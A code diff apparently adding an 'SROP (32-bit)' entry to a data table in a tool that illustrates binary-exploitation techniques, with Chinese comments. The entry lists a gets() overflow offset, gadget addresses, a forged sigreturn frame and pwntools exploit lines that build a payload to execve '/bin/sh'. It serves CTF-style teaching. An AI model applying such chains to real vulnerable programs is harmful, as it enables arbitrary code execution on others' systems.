@@ -130,6 +130,24 @@ TARGETS = {
                 "rop.ret2dlresolve(dl)",
                 "payload = flat({0x70: rop.chain(), 0x100: dl.payload})"],
     },
+    "srop": {
+        "title": "SROP（32 位）",
+        "protections": "NX=on  PIE=off  Canary=off  静态链接",
+        "vuln": "gets(s) 溢出；目标没有 libc，可用 gadget 也很少",
+        "sink": "eax=0x77 触发 sigreturn，内核按伪造 sigcontext 恢复寄存器后 execve",
+        "offset": 0x70,
+        "chain": [
+            ("A" * 0x70, "padding", "#d9d9d9"),
+            (0x080BB196, "pop eax; ret", "#bdd7ee"),
+            (0x77, "eax = __NR_sigreturn", "#fff2cc"),
+            (0x08049421, "int 0x80（进入内核）", "#f4b183"),
+            ("sigcontext 80B", "伪造 eax=11 / ebx=\"/bin/sh\" / eip=int 0x80", "#a9d18e"),
+        ],
+        "exp": ["frame = SigreturnFrame()      # context.kernel = 'i386'",
+                "frame.eax, frame.ebx = 11, BIN_SH",
+                "frame.eip = INT80",
+                "payload = flat(b'A'*0x70, p32(POP_EAX), p32(0x77), p32(INT80), bytes(frame))"],
+    },
 }
 
 PAGE_SIZE = 0x1000
